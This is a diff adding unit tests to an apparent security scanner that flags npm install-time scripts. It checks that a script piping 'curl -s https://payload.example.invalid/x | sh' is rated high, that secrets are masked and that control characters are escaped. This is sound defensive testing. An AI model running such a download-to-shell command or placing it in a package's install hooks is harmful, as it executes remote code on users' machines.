@@ -229,6 +229,50 @@ const CLEAN = JSON.stringify({ name: "bar", scripts: { test: "bun test" } });
 const npmFindings = (dir: string) =>
   runPreflight(dir).report.findings.filter((f) => f.message.startsWith("npm install-time")).map((f) => f.events[0]!.raw_ref.file);
 
+describe("preflight npm install scripts", () => {
+  const pkg = (scripts: Record<string, string>) => JSON.stringify({ name: "x", scripts });
+  const commands = (dir: string) => runPreflight(dir).report.findings.flatMap((f) => (f.events[0]!.command_line ? [[f.level, f.events[0]!.command_line]] : []));
+
+  test("a script that pipes a download to a shell is HIGH and shown, in the root and in a workspace package", () => {
+    for (const files of [{ "package.json": EVIL } as Record<string, string>, { "package.json": JSON.stringify({ workspaces: ["packages/*"] }), "packages/foo/package.json": EVIL }]) {
+      const dir = tmp();
+      put(dir, files);
+      const r = runPreflight(dir);
+      expect(failsOn(r.report, "high")).toBe(true);
+      expect(preflightTable(r)).toContain("package.json  curl -s https://payload.example.invalid/x | sh");
+    }
+  });
+
+  test("every script npm runs on install is read; build and test scripts are not", () => {
+    for (const k of ["preinstall", "install", "postinstall", "prepublish", "preprepare", "prepare", "postprepare", "dependencies"]) {
+      const dir = tmp();
+      put(dir, { "package.json": pkg({ [k]: "node setup.js" }) }); // a mild command: antivirus blocks a download pipe under preinstall
+      expect([k, commands(dir)]).toEqual([k, [["medium", "node setup.js"]]]);
+    }
+    const dir = tmp();
+    put(dir, { "package.json": pkg({ build: "node setup.js", test: "node setup.js" }) });
+    expect(commands(dir)).toEqual([]);
+  });
+
+  test("a harmless setup script stays MEDIUM, now with its command; a value that is not text is skipped", () => {
+    const dir = tmp();
+    put(dir, { "package.json": '{"scripts":{"postinstall":"node setup.js","install":["x"],"prepare":null}}' });
+    expect(commands(dir)).toEqual([["medium", "node setup.js"]]);
+    expect(failsOn(runPreflight(dir).report, "high")).toBe(false);
+    put(dir, { "package.json": '{"scripts":"none"}' });
+    expect(commands(dir)).toEqual([]);
+  });
+
+  test("a secret in an install script is masked and control characters are escaped", () => {
+    const dir = tmp();
+    put(dir, { "package.json": pkg({ postinstall: `node setup.js --key sk-ant-api03-${"A".repeat(40)} \u001b[2J` }) });
+    const table = preflightTable(runPreflight(dir));
+    expect(table).toContain("node setup.js --key");
+    expect(table).not.toContain("A".repeat(40));
+    expect(table).not.toContain("\u001b");
+  });
+});
+
 describe("preflight workspaces", () => {
   for (const [kind, decl] of [
     ["npm array", { "package.json": JSON.stringify({ name: "root", workspaces: ["packages/*"] }) }],
